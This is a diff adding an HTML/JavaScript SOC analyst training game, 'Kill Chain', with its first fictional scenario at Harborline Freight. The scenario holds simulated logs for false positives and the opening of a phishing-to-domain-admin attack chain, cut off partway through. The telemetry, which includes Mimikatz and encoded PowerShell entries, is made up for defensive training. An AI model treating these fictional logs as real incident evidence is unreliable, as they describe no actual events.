@@ -1,0 +1,1183 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
+<title>Kill Chain — Night-Shift SOC Analyst Sim</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500;600;700&family=IBM+Plex+Sans:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+:root{--bg:#06090d;--p1:#0d131a;--p2:#131b25;--p3:#1a2430;--bd:#223041;--tx:#d9e3ee;--mu:#7d8da1;--ac:#36e0a0;--am:#f5b942;--or:#ff8a3d;--rd:#ff4d6d;--bl:#5aa8ff;--vi:#b48cff;--cy:#3fd0e0;--pk:#ff7ad9;--mono:'IBM Plex Mono',ui-monospace,Menlo,monospace;--sans:'IBM Plex Sans',system-ui,-apple-system,sans-serif}
+*{box-sizing:border-box;margin:0;padding:0}
+html,body{height:100%;background:var(--bg);color:var(--tx);font-family:var(--sans);-webkit-tap-highlight-color:transparent;-webkit-text-size-adjust:100%}
+body{overflow:hidden;background:radial-gradient(1200px 600px at 50% -200px,#0c1f1a 0%,var(--bg) 60%)}
+#app{height:100dvh;height:100vh;height:100dvh;display:flex;flex-direction:column;max-width:820px;margin:0 auto;position:relative}
+button{font:inherit;color:inherit;background:none;border:0;cursor:pointer;text-align:left}
+.mono{font-family:var(--mono)}
+.mu{color:var(--mu)}.small{font-size:12px}.pad{padding:8px 16px}
+h4{font-size:11px;letter-spacing:.14em;text-transform:uppercase;color:var(--mu);margin:22px 0 8px;font-weight:600}
+h4 small{letter-spacing:0;text-transform:none;font-weight:400;margin-left:6px;opacity:.8}
+.scr{flex:1;overflow-y:auto;padding:24px 18px 40px;-webkit-overflow-scrolling:touch}
+/* menu */
+.hero{padding:26px 0 18px}
+.eyebrow{font-family:var(--mono);font-size:10.5px;letter-spacing:.2em;color:var(--ac);opacity:.85}
+.hero h1{font-family:var(--mono);font-weight:700;font-size:54px;line-height:.95;letter-spacing:-.02em;margin:14px 0 12px;text-shadow:0 0 24px rgba(54,224,160,.18)}
+.hero h1 span{display:block;color:var(--rd);text-shadow:0 0 24px rgba(255,77,109,.25)}
+.hero h1 .lnk{display:inline-block;width:.55em;height:.12em;background:var(--mu);vertical-align:middle;margin:0 .08em;opacity:.5}
+.sub{color:var(--mu);font-size:15px;line-height:1.5;max-width:34em}
+.rank{display:flex;align-items:center;gap:10px;margin:8px 0 18px;padding:12px 14px;border:1px solid var(--bd);border-radius:12px;background:var(--p1)}
+.rank span{font-size:11px;letter-spacing:.14em;text-transform:uppercase;color:var(--mu)}
+.rank b{font-family:var(--mono);color:var(--ac);font-weight:600}
+.nights{display:grid;gap:12px}
+.night{position:relative;display:block;width:100%;padding:16px 16px 16px 18px;border:1px solid var(--bd);border-radius:14px;background:linear-gradient(180deg,var(--p2),var(--p1));overflow:hidden}
+.night:before{content:"";position:absolute;left:0;top:0;bottom:0;width:3px;background:var(--ac)}
+.night.locked{opacity:.45}.night.locked:before{background:var(--mu)}
+.nn{font-family:var(--mono);font-size:11px;letter-spacing:.16em;color:var(--ac)}
+.nt{font-size:21px;font-weight:700;margin:4px 0 4px}
+.ng{color:var(--mu);font-size:13.5px;line-height:1.45;padding-right:56px}
+.best{position:absolute;right:14px;top:14px;font-family:var(--mono);font-size:28px;font-weight:700;text-align:center;line-height:1}
+.best small{display:block;font-size:10px;color:var(--mu);font-weight:500;margin-top:4px}
+.lock{font-family:var(--mono);font-size:11px;color:var(--mu);margin-top:8px}
+.g-S{color:var(--cy)}.g-A{color:var(--ac)}.g-B{color:#9be36a}.g-C{color:var(--am)}.g-D{color:var(--or)}.g-F{color:var(--rd)}
+.foot{color:var(--mu);font-size:12px;margin-top:22px;line-height:1.5}
+/* brief */
+.back{color:var(--mu);font-size:14px;margin-bottom:16px}
+.brief h2{font-size:30px;margin:6px 0 10px}
+.lead{font-size:16px;line-height:1.55;color:#c3cfdc}
+.card{border:1px solid var(--bd);background:var(--p1);border-radius:12px;padding:14px 16px;margin-top:14px}
+.card h4{margin:0 0 8px}
+.card ul,.card ol{padding-left:18px;display:grid;gap:7px;font-size:14px;line-height:1.5;color:#c3cfdc}
+.card summary{font-size:11px;letter-spacing:.14em;text-transform:uppercase;color:var(--mu);font-weight:600;cursor:pointer;list-style:none}
+.card summary::-webkit-details-marker{display:none}
+.card summary:after{content:" +";}
+details[open] summary:after{content:" −"}
+details[open] summary{margin-bottom:10px}
+.based{font-size:13px;color:var(--mu);line-height:1.5;margin-top:16px;padding:12px 14px;border-left:2px solid var(--vi);background:rgba(180,140,255,.06);border-radius:0 8px 8px 0}
+.based b{color:var(--vi);font-weight:600}
+.primary{display:block;width:100%;text-align:center;background:var(--ac);color:#03140d;font-weight:700;padding:15px;border-radius:12px;margin-top:18px;font-size:16px;letter-spacing:.02em}
+.primary.alt{background:var(--p3);color:var(--tx);border:1px solid var(--bd)}
+.ghost{display:block;width:100%;text-align:center;border:1px solid var(--bd);padding:12px;border-radius:12px;margin-top:10px;color:#c3cfdc}
+.ghost small{color:var(--am);margin-left:6px;font-family:var(--mono)}
+.row{display:grid;gap:0}
+/* game */
+.top{display:flex;align-items:center;gap:10px;padding:10px 14px;border-bottom:1px solid var(--bd);background:rgba(6,9,13,.9)}
+.brand{flex:1;min-width:0}
+.brand b{display:block;font-family:var(--mono);font-size:12px;letter-spacing:.16em;color:var(--ac)}
+.brand span{display:block;font-size:12px;color:var(--mu);white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.clk{font-family:var(--mono);font-size:24px;font-weight:600;letter-spacing:.02em}
+.top.paused .clk{color:var(--am);animation:blink 1.2s steps(2) infinite}
+@keyframes blink{50%{opacity:.35}}
+.spd{display:flex;border:1px solid var(--bd);border-radius:9px;overflow:hidden}
+.spd button{font-family:var(--mono);font-size:12px;padding:7px 8px;color:var(--mu);min-width:32px;text-align:center}
+.spd button.on{background:var(--p3);color:var(--tx)}
+.strip{display:flex;align-items:center;gap:14px;padding:8px 14px;font-size:12.5px;color:var(--mu);border-bottom:1px solid var(--bd);background:var(--p1)}
+.strip b{color:var(--tx);font-family:var(--mono)}
+.grow{flex:1}
+.handoff{font-size:12px;border:1px solid var(--bd);padding:5px 10px;border-radius:8px;color:#c3cfdc}
+main#view{flex:1;overflow-y:auto;padding:4px 12px 24px;-webkit-overflow-scrolling:touch}
+.tabs{display:flex;border-top:1px solid var(--bd);background:var(--p1);padding-bottom:env(safe-area-inset-bottom)}
+.tabs button{flex:1;text-align:center;padding:13px 4px 14px;font-size:13.5px;color:var(--mu);font-weight:500;position:relative}
+.tabs button.on{color:var(--tx)}
+.tabs button.on:after{content:"";position:absolute;top:0;left:25%;right:25%;height:2px;background:var(--ac)}
+.tabs i{font-style:normal;font-family:var(--mono);font-size:10.5px;background:var(--rd);color:#fff;border-radius:9px;padding:1px 6px;margin-left:6px;vertical-align:1px}
+.sec{font-size:11px;letter-spacing:.14em;text-transform:uppercase;color:var(--mu);margin:16px 4px 8px;font-weight:600}
+.empty{text-align:center;padding:70px 20px;color:#c3cfdc}
+.empty .mu{margin-top:6px;font-size:13px}
+.pulse{width:12px;height:12px;border-radius:50%;background:var(--ac);margin:0 auto 18px;box-shadow:0 0 0 0 rgba(54,224,160,.6);animation:pl 2s infinite}
+@keyframes pl{70%{box-shadow:0 0 0 16px rgba(54,224,160,0)}100%{box-shadow:0 0 0 0 rgba(54,224,160,0)}}
+.allclear{margin:14px 4px;padding:12px 14px;border:1px dashed var(--bd);border-radius:12px;color:var(--mu);font-size:13px}
+.card.alertc,.acard{display:flex;align-items:center;gap:0;width:100%;border:1px solid var(--bd);background:var(--p2);border-radius:12px;margin-bottom:8px;overflow:hidden;position:relative}
+.acard .bar{align-self:stretch;width:4px;flex:none}
+.acard .cb{flex:1;padding:11px 12px;min-width:0}
+.acard .ct{font-size:14.5px;font-weight:600;line-height:1.3}
+.acard .cm{font-size:12px;color:var(--mu);margin-top:4px;font-family:var(--mono)}
+.acard.closed{opacity:.55;background:var(--p1)}
+.acard .new{position:absolute;top:10px;right:10px;width:7px;height:7px;border-radius:50%;background:var(--bl)}
+.age{font-family:var(--mono);font-size:12px;color:var(--mu);padding:0 12px}
+.age.late{color:var(--rd);font-weight:600}
+.vd{font-size:11px;font-weight:600;padding:3px 8px;border-radius:6px;margin-right:10px}
+.vd.mal{background:rgba(255,77,109,.15);color:var(--rd)}.vd.benign{background:rgba(54,224,160,.12);color:var(--ac)}
+.sev-Critical .bar,.sevtag.sev-Critical{background:var(--rd)}
+.sev-High .bar,.sevtag.sev-High{background:var(--or)}
+.sev-Medium .bar,.sevtag.sev-Medium{background:var(--am)}
+.sev-Low .bar,.sevtag.sev-Low{background:var(--bl)}
+.sv{font-weight:600}
+.sev-Critical .sv{color:var(--rd)}.sev-High .sv{color:var(--or)}.sev-Medium .sv{color:var(--am)}.sev-Low .sv{color:var(--bl)}
+.search{position:sticky;top:0;background:var(--bg);padding:10px 2px 8px;z-index:2}
+.search input{width:100%;background:var(--p2);border:1px solid var(--bd);color:var(--tx);border-radius:10px;padding:11px 12px;font:14px var(--mono);outline:none}
+.search input:focus{border-color:var(--ac)}
+.cnt{font-size:11.5px;color:var(--mu);margin:2px 4px 8px;font-family:var(--mono)}
+.ev{border:1px solid var(--bd);background:var(--p1);border-radius:9px;padding:8px 10px;margin-bottom:6px}
+.ev.soar{border-color:rgba(54,224,160,.35);background:rgba(54,224,160,.05)}
+.eh{display:flex;gap:8px;align-items:center;margin-bottom:4px}
+.et{font-family:var(--mono);font-size:11px;color:var(--mu)}
+.es{font-family:var(--mono);font-size:10.5px;color:var(--cy);background:rgba(63,208,224,.09);padding:1px 6px;border-radius:5px}
+.ex{font-family:var(--mono);font-size:12px;line-height:1.55;word-break:break-word;color:#c9d5e2}
+.ent{border-bottom:1px dotted currentColor;cursor:pointer;font-weight:600;padding:0 1px;border-radius:3px}
+.k-host{color:var(--bl)}.k-user{color:var(--am)}.k-ip{color:var(--pk)}.k-domain{color:var(--pk)}.k-key{color:var(--vi)}.k-vendor{color:var(--cy)}.k-device{color:#9be36a}
+.ent.off{text-decoration:line-through;opacity:.75}
+.erow{display:flex;align-items:center;gap:10px;width:100%;padding:10px 12px;border:1px solid var(--bd);border-radius:10px;background:var(--p1);margin-bottom:6px}
+.erow .dot{width:8px;height:8px;border-radius:50%;background:currentColor;flex:none}
+.erow .dot.off{background:transparent;border:2px solid currentColor}
+.el{flex:1;min-width:0;font-family:var(--mono);font-size:13px;font-weight:600}
+.el small{display:block;font-family:var(--sans);font-weight:400;font-size:12px;color:var(--mu);margin-top:2px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.st{font-size:11px;color:var(--mu);white-space:nowrap}.st.off{color:var(--ac);font-weight:600}
+.grp{font-size:11px;color:var(--mu);margin:14px 4px 6px;letter-spacing:.06em}
+.card.intel{margin:12px 2px 4px}
+/* sheet */
+.sheet{position:absolute;inset:0;z-index:20}
+.sheet.hidden{display:none}
+.shade{position:absolute;inset:0;background:rgba(0,0,0,.55)}
+.panel{position:absolute;left:0;right:0;bottom:0;top:6%;background:var(--p1);border-top:1px solid var(--bd);border-radius:18px 18px 0 0;display:flex;flex-direction:column;box-shadow:0 -20px 60px rgba(0,0,0,.5)}
+.sheet.fresh .panel{animation:up .22s ease-out}
+@keyframes up{from{transform:translateY(40px);opacity:.4}to{transform:none;opacity:1}}
+.shead{display:flex;align-items:center;justify-content:space-between;padding:12px 14px;border-bottom:1px solid var(--bd)}
+.shead button{font-size:14px;color:var(--mu);padding:4px 6px;min-width:60px}
+.shead button:last-child{text-align:right;font-size:18px}
+.sk{font-size:11px;letter-spacing:.14em;text-transform:uppercase;color:var(--mu);font-weight:600}
+.sbody{flex:1;overflow-y:auto;padding:16px 16px 40px;-webkit-overflow-scrolling:touch}
+.sbody h2{font-size:20px;line-height:1.3;margin:8px 0 6px}
+.sevtag{display:inline-block;font-size:11px;font-weight:700;color:#0b0f14;padding:3px 8px;border-radius:6px;letter-spacing:.04em}
+.meta{font-family:var(--mono);font-size:12px;color:var(--mu)}
+.desc{font-size:14.5px;line-height:1.55;color:#c3cfdc;margin-top:10px}
+.chips{display:flex;flex-wrap:wrap;gap:8px}
+.chip{font-family:var(--mono);font-size:12.5px;font-weight:600;border:1px solid currentColor;border-radius:9px;padding:7px 10px;background:rgba(255,255,255,.02)}
+.chip small{display:block;font-family:var(--sans);font-weight:400;font-size:10.5px;color:var(--mu);margin-top:1px}
+.chip.off{border-style:dashed;opacity:.8}
+.verdict{display:grid;grid-template-columns:1fr 1fr;gap:10px;margin-top:22px}
+.verdict button{text-align:center;padding:15px;border-radius:12px;font-weight:700;font-size:15px}
+.verdict .mal{background:rgba(255,77,109,.14);color:var(--rd);border:1px solid rgba(255,77,109,.5)}
+.verdict .ben{background:rgba(54,224,160,.1);color:var(--ac);border:1px solid rgba(54,224,160,.45)}
+.verdict+p{margin-top:8px;text-align:center}
+.closed{margin-top:20px;padding:12px 14px;border-radius:12px;border:1px solid var(--bd);font-size:14px;display:flex;align-items:center;gap:8px;flex-wrap:wrap}
+.closed.mal b{color:var(--rd)}.closed.benign b{color:var(--ac)}
+.closed button{margin-left:auto;font-size:12.5px;color:var(--mu);border:1px solid var(--bd);border-radius:8px;padding:5px 10px}
+.hint{margin-top:16px;padding:12px 14px;border-radius:12px;background:rgba(245,185,66,.08);border:1px solid rgba(245,185,66,.35);font-size:14px;line-height:1.5}
+.hint b{color:var(--am)}
+.kind{font-size:11px;letter-spacing:.14em;text-transform:uppercase;font-weight:700}
+.status{margin-top:12px;font-size:14px;color:var(--mu)}
+.status b{color:var(--tx)}.status.off b{color:var(--ac)}
+.act{display:block;width:100%;text-align:center;margin-top:14px;padding:14px;border-radius:12px;font-weight:700;font-size:15px;background:rgba(255,77,109,.14);color:var(--rd);border:1px solid rgba(255,77,109,.5)}
+.act.undo{background:var(--p3);color:#c3cfdc;border-color:var(--bd)}
+.act.armed{background:var(--rd);color:#fff;animation:none}
+.act.undo.armed{background:var(--am);color:#111}
+/* toast / dialog */
+#toast{position:absolute;left:12px;right:12px;top:58px;z-index:40;padding:11px 14px;border-radius:12px;background:#1d2835;border:1px solid var(--bd);font-size:13.5px;box-shadow:0 10px 30px rgba(0,0,0,.4);transform:translateY(-12px);opacity:0;pointer-events:none;transition:.2s;border-left:4px solid var(--ac)}
+#toast.show{opacity:1;transform:none}
+#toast.sev-Critical{border-left-color:var(--rd)}#toast.sev-High{border-left-color:var(--or)}#toast.sev-Medium{border-left-color:var(--am)}#toast.sev-Low{border-left-color:var(--bl)}
+.dlg{position:absolute;inset:0;z-index:50;background:rgba(0,0,0,.7);display:flex;align-items:center;justify-content:center;padding:20px}
+.dlg .box{background:var(--p1);border:1px solid var(--bd);border-radius:16px;padding:20px;max-width:420px;width:100%}
+.dlg h3{font-size:19px;margin-bottom:8px}
+.dlg p{color:#c3cfdc;font-size:14.5px;line-height:1.55}
+.breach{text-align:center}
+.breach .bx{font-size:40px;color:var(--rd);margin-bottom:6px}
+.breach h3{color:var(--rd)}
+/* debrief */
+.gradebox{display:flex;gap:16px;align-items:center;margin:14px 0 6px;padding:16px;border:1px solid var(--bd);border-radius:14px;background:var(--p1)}
+.grade{font-family:var(--mono);font-size:64px;font-weight:700;line-height:1;min-width:64px;text-align:center}
+.outcome{font-size:18px;font-weight:700;margin-bottom:4px}
+.outcome.good{color:var(--ac)}.outcome.mid{color:var(--am)}.outcome.bad{color:var(--rd)}
+.gradebox p{font-size:13.5px;line-height:1.5;color:#c3cfdc}
+.score{font-family:var(--mono);font-size:15px;margin-top:8px;font-weight:600}
+.score small{color:var(--mu);font-weight:400;margin-left:6px}
+.lines{border:1px solid var(--bd);border-radius:12px;overflow:hidden}
+.ln{display:flex;justify-content:space-between;gap:12px;padding:10px 12px;font-size:13.5px;border-bottom:1px solid var(--bd);background:var(--p1)}
+.ln:last-child{border-bottom:0}
+.ln b{font-family:var(--mono)}.ln .pos{color:var(--ac)}.ln .neg{color:var(--rd)}
+.chain{border:1px solid var(--bd);border-radius:12px;padding:12px 14px;background:var(--p1);margin-bottom:10px}
+.chn{font-size:13px;font-weight:700;margin-bottom:10px}
+.stp{display:flex;gap:12px;align-items:flex-start;position:relative;padding-bottom:12px}
+.stp:last-child{padding-bottom:0}
+.stp:not(:last-child):before{content:"";position:absolute;left:5px;top:14px;bottom:0;width:2px;background:var(--bd)}
+.sd{width:12px;height:12px;border-radius:50%;flex:none;margin-top:3px;border:2px solid var(--mu)}
+.stp b{font-size:13.5px;display:block}.stp small{font-size:12px;color:var(--mu);font-family:var(--mono)}
+.stp.hit .sd{background:var(--rd);border-color:var(--rd)}.stp.hit small{color:var(--rd)}
+.stp.blk .sd{background:var(--ac);border-color:var(--ac)}.stp.blk small{color:var(--ac)}
+.stp.pend .sd{border-color:var(--am)}.stp.pend small{color:var(--am)}
+.stp.nev{opacity:.5}
+.rv{border:1px solid var(--bd);border-radius:12px;padding:12px 14px;background:var(--p1);margin-bottom:8px}
+.rh{display:flex;gap:8px;align-items:flex-start}
+.ri{font-family:var(--mono);font-weight:700;width:16px}
+.rv.ok .ri{color:var(--ac)}.rv.wrong .ri{color:var(--rd)}.rv.open .ri{color:var(--am)}
+.rh b{flex:1;font-size:14px;line-height:1.35}
+.rp{font-family:var(--mono);font-size:12.5px;color:var(--mu)}
+.rm{font-size:12px;color:var(--mu);margin:4px 0 6px 24px}
+.rv p{font-size:13.5px;line-height:1.55;color:#c3cfdc;margin-left:24px}
+.tp-tag{color:var(--rd);font-weight:600}.fp-tag{color:var(--ac);font-weight:600}
+.cr{display:flex;gap:10px;padding:8px 12px;border-bottom:1px solid var(--bd);font-size:13px;background:var(--p1);align-items:center}
+.cr:last-child{border-bottom:0}
+.cr .m{font-family:var(--mono);font-weight:700;width:14px}
+.cr .ok{color:var(--ac)}.cr .bad{color:var(--rd)}
+.cr span.l{flex:1;font-family:var(--mono)}
+.cr span.n{color:var(--mu);font-size:12px}
+.crw{border:1px solid var(--bd);border-radius:12px;overflow:hidden}
+@media (min-width:700px){.hero h1{font-size:72px}.scr{padding:32px 28px 48px}}
+</style>
+</head>
+<body>
+<div id="app"></div>
+<script>
+"use strict";
+const R = String.raw;
+
+/* ============================== SCENARIOS ============================== */
+
+const HOWTO = [
+  "Alerts land in the <b>Queue</b>. Open one, read the evidence, and close it as <b>Malicious</b> or <b>Benign</b>.",
+  "Tap any highlighted <b>host, user, IP or credential</b> to pivot: you'll see every event that involves it, and the button to contain it.",
+  "New evidence keeps arriving <b>after</b> an alert fires. Go back and look again.",
+  "The change calendar (<b>ITSM</b> events in Logs) explains a lot of the scary stuff. Check it before you panic.",
+  "Containing something innocent costs the business. Missing the attacker costs far more. Your verdict and your containment are scored separately.",
+  "The attacker moves on a schedule. Cut off what they depend on and the rest of the chain never happens.",
+  "The clock runs in real time (1×, 2×, 4×). Pause whenever you need to think."
+];
+
+const SCN = [
+/* --------------------------------- NIGHT 1 --------------------------------- */
+{
+ id:'n1', num:1, name:'Invoice Season',
+ tag:'Quarter-end at Harborline Freight. Accounting is working late, and so is someone else.',
+ based:'The classic phishing → Kerberoast → DCSync path behind a huge share of ransomware cases. Learn it here, because every other night builds on it.',
+ brief:'This is your first overnight on the Harborline Freight SOC desk. Finance is closing the quarter, so accounting staff are online late. That makes it a good night for invoice-themed phishing. The day shift left a busy change calendar.',
+ intel:[
+  'Invoice-themed phishing with macro-enabled attachments is up this month across logistics.',
+  'Tonight\u2019s approved changes: svc_backup password rotation, a US VPN gateway maintenance window, an external pentest (Redline Security), and FS-02 disk work.',
+  'Domain controller: DC-01. Domain admins: adm.kowalski.'
+ ],
+ ents:{
+  'host:WS-ACCT-14':['Workstation · Accounting · primary user j.ramirez · 10.20.4.114',50],
+  'host:FS-02':['File server · finance shares · 10.20.2.15',150],
+  'host:DC-01':['Domain controller · 10.20.0.10',500],
+  'host:BKP-01':['Backup server (Veeam) · 10.20.1.30',150],
+  'host:SEC-PT-01':['Pentest jump box · lab VLAN · 10.99.0.5',30],
+  'host:WS-MKT-03':['Workstation · Marketing · primary user l.ortiz · 10.20.5.33',50],
+  'host:WS-IT-07':['Workstation · IT Ops · primary user r.hale · 10.20.3.21',50],
+  'host:SQL-01':['SQL server · ERP database · 10.20.2.20',200],
+  'user:j.ramirez':['Jamie Ramirez · Accounts Payable',40],
+  'user:svc_sql':['Service account · runs MSSQL on SQL-01 · has an SPN',150],
+  'user:adm.kowalski':['Ben Kowalski (admin) · member of Domain Admins',120],
+  'user:m.chen':['Mei Chen · Sales Director',40],
+  'user:svc_backup':['Service account · Veeam backup jobs',150],
+  'user:ext.pentest':['Contractor · Redline Security (pentest)',20],
+  'user:t.nguyen':['Tran Nguyen · IT Helpdesk',40],
+  'user:a.patel.adm':['Asha Patel (admin account) · new sysadmin',40],
+  'user:l.ortiz':['Luis Ortiz · Marketing',40],
+  'user:r.hale':['Robin Hale · IT Ops / SCCM admin',40],
+  'user:d.brooks':['Dana Brooks · Logistics Manager',40],
+  'ip:185.220.101.47':['External · no reputation history · hosting ASN',0],
+  'ip:203.0.113.10':['External · Frankfurt, DE',250],
+  'ip:98.51.22.14':['External · residential ISP · Raleigh, US',20],
+  'ip:45.153.160.2':['External · hosting provider · Amsterdam, NL',0],
+  'domain:invoice-portal-secure.com':['Domain registered 3 days ago',0],
+  'domain:wetransfer.com':['Public file-sharing service',80]
+ },
+ alias:{'10.20.4.114':'host:WS-ACCT-14','10.20.2.15':'host:FS-02','10.20.0.10':'host:DC-01','10.20.1.30':'host:BKP-01','10.99.0.5':'host:SEC-PT-01','10.20.5.33':'host:WS-MKT-03','10.20.3.21':'host:WS-IT-07','10.20.2.20':'host:SQL-01'},
+ bg:[
+  [0.4,'ITSM',R`CHG-2295 in progress: VPN gateway gp-us-east-01 maintenance 22:30–02:00. Clients fail over to gp-fra-01 (egress 203.0.113.10).`],
+  [1,'ITSM',R`CHG-2291 implemented: quarterly password rotation for svc_backup. Owner r.hale. Follow-up: update the stored credential in Veeam on BKP-01.`],
+  [2,'ITSM',R`CHG-2304 approved: external penetration test by Redline Security, 11/20–11/22. Scope: lab VLAN 10.99.0.0/24 only. Jump box SEC-PT-01, tester account ext.pentest.`],
+  [3,'Win 4624',R`host=SQL-01 type=5 (service) account=HARBORLINE\svc_sql`],
+  [5,'Entra ID',R`signin user=d.brooks result=success ip=73.140.8.22 loc=Jacksonville,US app=Outlook mfa=push_approved`],
+  [6,'VPN',R`GlobalProtect connect user=t.nguyen gateway=gp-fra-01 egress=203.0.113.10`],
+  [8,'Entra ID',R`signin user=t.nguyen result=success ip=203.0.113.10 loc=Frankfurt,DE app=Teams`],
+  [9,'Win 4624',R`host=WS-ACCT-14 type=2 (interactive) account=HARBORLINE\j.ramirez`],
+  [16,'Proxy',R`host=WS-ACCT-14 user=j.ramirez GET https://harborline.sharepoint.com/sites/AP-Close bytes_out=12KB`],
+  [33,'Win 4624',R`host=SQL-01 type=5 (service) account=HARBORLINE\svc_sql`],
+  [63,'Win 4624',R`host=SQL-01 type=5 (service) account=HARBORLINE\svc_sql`],
+  [93,'Win 4624',R`host=SQL-01 type=5 (service) account=HARBORLINE\svc_sql`],
+  [123,'Win 4624',R`host=SQL-01 type=5 (service) account=HARBORLINE\svc_sql`],
+  [145,'ITSM',R`CHG-2310 in progress: adm.kowalski expanding the finance share volume on FS-02 (window 01:30–02:15).`],
+  [150,'Win 4624',R`host=FS-02 type=10 (RDP) account=HARBORLINE\adm.kowalski src=10.20.3.21`],
+  [196,'Win 4779',R`host=FS-02 account=HARBORLINE\adm.kowalski note="RDP session disconnected, not logged off"`],
+  [240,'Proxy',R`host=WS-IT-07 user=r.hale GET https://learn.microsoft.com bytes_out=3KB`]
+ ],
+ noise:[
+  {id:'n1a',t:24,sev:'Medium',src:'Identity',title:'Impossible travel: m.chen (Raleigh → Frankfurt in 4 min)',
+   desc:'Two successful sign-ins for the same user, 6,700 km apart, four minutes apart.',
+   ev:[[19.5,'Entra ID',R`signin user=m.chen result=success ip=98.51.22.14 loc=Raleigh,US app=Outlook (mobile)`,1],
+       [23.2,'VPN',R`GlobalProtect connect user=m.chen gateway=gp-fra-01 client_ip=98.51.22.14 assigned=10.30.0.88 egress=203.0.113.10`],
+       [23.6,'Entra ID',R`signin user=m.chen result=success ip=203.0.113.10 loc=Frankfurt,DE app=Teams (laptop)`,1]],
+   hint:'Pivot on 203.0.113.10. Who else signs in from there, and what is the change calendar doing to the VPN tonight?',
+   explain:'False positive. The US VPN gateway is down for CHG-2295, so laptops fail over to the Frankfurt gateway and egress from 203.0.113.10. m.chen\u2019s phone is at home in Raleigh and her laptop is on the VPN. Blocking 203.0.113.10 would cut off everyone on that gateway.'},
+  {id:'n1b',t:52,sev:'Medium',src:'SIEM',title:'Brute force: 48 failed logons for svc_backup',
+   desc:'48 failed authentications for a service account in 10 minutes.',
+   ev:[[50,'Veeam',R`BKP-01 job="Nightly-FS" status=failed error="logon failure: password expired" account=svc_backup`],
+       [51,'Win 4625',R`host=DC-01 account=svc_backup src=10.20.1.30 status=0xC000006D substatus=0xC0000071 count=48 window=10m`,1]],
+   hint:'Look up what SubStatus 0xC0000071 means, and check which machine the failures come from.',
+   explain:'False positive. SubStatus 0xC0000071 means the password has expired. Every failure comes from the backup server right after the scheduled rotation in CHG-2291, because Veeam still holds the old credential. It\u2019s a misconfiguration ticket for the morning. Disabling svc_backup would only break backups.'},
+  {id:'n1c',t:88,sev:'High',src:'EDR',title:'Credential theft tool detected: Mimikatz',
+   desc:'EDR matched a known credential-dumping tool signature.',
+   ev:[[86,'Sysmon 3',R`host=SEC-PT-01 image=mimikatz.exe dst=10.99.0.21:445`],
+       [88,'EDR',R`detect host=SEC-PT-01 user=REDLINE\ext.pentest file=C:\Tools\mimikatz\x64\mimikatz.exe signature=HackTool:Win64/Mimikatz action=allowed (policy: PentestExclusion)`,1]],
+   hint:'Who is ext.pentest, and is 10.99.0.21 inside an approved scope?',
+   explain:'False positive. This is the authorized Redline pentest (CHG-2304), on the approved jump box, against the in-scope lab VLAN. Worth a note in the handoff, but it isn\u2019t an incident.'},
+  {id:'n1d',t:132,sev:'High',src:'Identity',title:'User added to privileged group: Server Operators',
+   desc:'A new admin account was added to a built-in privileged group.',
+   ev:[[128,'ITSM',R`REQ-8812 fulfilled by t.nguyen: create a.patel.adm and add to Server Operators. Approved by IT Manager S. Oduya.`],
+       [132,'Win 4728',R`host=DC-01 subject=HARBORLINE\t.nguyen member=a.patel.adm group="Server Operators"`,1]],
+   hint:'Search the ITSM feed for a.patel.adm.',
+   explain:'False positive. A ticketed, manager-approved onboarding (REQ-8812), done by the helpdesk analyst named on the ticket.'},
+  {id:'n1e',t:180,sev:'Medium',src:'Proxy',title:'Large upload to a file-sharing site (2.3 GB)',
+   desc:'A workstation uploaded 2.3 GB to a public file-sharing service.',
+   ev:[[170,'ITSM',R`REQ-8790 l.ortiz: send final Q4 campaign cut to agency (Brightwave Media) via WeTransfer.`],
+       [176,'Sysmon 11',R`host=WS-MKT-03 image=Adobe Premiere Pro.exe file=D:\Exports\Harborline_Q4_Campaign_FINAL_v7.mp4 size=2.3GB`],
+       [180,'Proxy',R`host=WS-MKT-03 user=l.ortiz POST https://wetransfer.com/api/v4/transfers bytes_out=2.31GB category=FileSharing (approved)`,1]],
+   hint:'What was the file, and is there a request behind it?',
+   explain:'False positive. A 2.3 GB video export sent to the ad agency under REQ-8790, through an approved service.'},
+  {id:'n1f',t:228,sev:'Medium',src:'EDR',title:'Encoded PowerShell execution',
+   desc:'PowerShell ran with -EncodedCommand and ExecutionPolicy Bypass.',
+   ev:[[227,'SCCM',R`deployment="Nov Patch Compliance Check" target=WS-IT-07 status=running initiator=r.hale`],
+       [228,'Sysmon 1',R`host=WS-IT-07 user="NT AUTHORITY\SYSTEM" parent=CcmExec.exe image=powershell.exe cmd="powershell.exe -NoProfile -ExecutionPolicy Bypass -EncodedCommand JABwAGEAdABjAGgA..." signer="Harborline IT" (valid)`,1]],
+   hint:'Same technique as an earlier alert. Compare the parent process.',
+   explain:'False positive. The parent is CcmExec.exe (the SCCM client), it runs as SYSTEM, the script is signed, and it belongs to a scheduled compliance deployment. Compare it with WINWORD.EXE spawning hidden PowerShell: same technique, completely different context.'}
+ ],
+ chains:[
+  {name:'Main intrusion: phish → domain admin', main:true, delay:{ent:'ip:185.220.101.47',mins:45},
+   steps:[
+    {id:'n1c1',t:12,stage:'Initial access (phishing)',sev:'Medium',src:'Email Gateway',title:'Macro-enabled attachment from a newly registered domain',
+     desc:'The gateway delivered a .docm attachment. The sender domain was registered 3 days ago, and the sandbox timed out before detonating the file.',
+     req:[],adds:['host:WS-ACCT-14','ip:185.220.101.47'],
+     ev:[[-0.6,'EmailGW',R`action=delivered from=billing@invoice-portal-secure.com to=j.ramirez@harborline.local subject="Overdue invoice #44721 - final notice" attachment=Invoice_44721.docm sandbox=timeout`,1],
+         [2.3,'Sysmon 1',R`host=WS-ACCT-14 user=HARBORLINE\j.ramirez image=WINWORD.EXE cmd="WINWORD.EXE /n C:\Users\j.ramirez\Downloads\Invoice_44721.docm"`],
+         [2.9,'Sysmon 3',R`host=WS-ACCT-14 image=WINWORD.EXE dst=185.220.101.47:443 proto=tcp`]],
+     hint:'Pivot on WS-ACCT-14 a few minutes after the alert. Did anyone open it, and did Word call out anywhere?',
